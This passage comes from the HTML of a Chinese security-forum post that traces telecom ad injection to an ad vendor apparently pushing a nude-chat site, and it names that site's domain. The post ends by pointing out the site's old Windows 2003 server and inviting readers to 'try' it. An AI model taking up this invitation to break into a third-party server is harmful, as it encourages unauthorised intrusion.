+另外还通过<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffhfg.vipsinaapp.com%2Fbaidua.php" target="_blank">http://fhfg.vipsinaapp.com/baidua.php</a>，推送了一个美图站：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ftu.91472.com%2Fhtm%2F1321WWWbaiducomsogoucomgooglecomwwwxiwujicom9147221comWWXXGSXUYUSS%3F111111111" target="_blank">http://tu.91472.com/htm/1321WWWbaiducomsogoucomgooglecomwwwxiwujicom9147221comWWXXGSXUYUSS?111111111</a>，发现该美图站跟直接访问：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.jiankangwang.xyz%2F" target="_blank">http://www.jiankangwang.xyz/</a>是一致的。<br>
+<br>
+<font color="Red">因此得出的结论是该电信流量广告商（ad.adtina.com）自己推送裸聊站。网上搜了下，该域名使用了隐私保护，但是已经臭名昭著，骂声一片。<br>
+<br>
+对于域名<a href="https://www.t00ls.com/" target="_blank">http://www.jiankangwang.xyz</a>，注册邮箱为<a href="/cdn-cgi/l/email-protection#4c382a35383f0c7d7e7a622f2321"><span class="__cf_email__" data-cfemail="5327352a2720136261657d303c3e">[email&nbsp;protected]</span></a>，2003服务器，大家可以试试：）</font></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
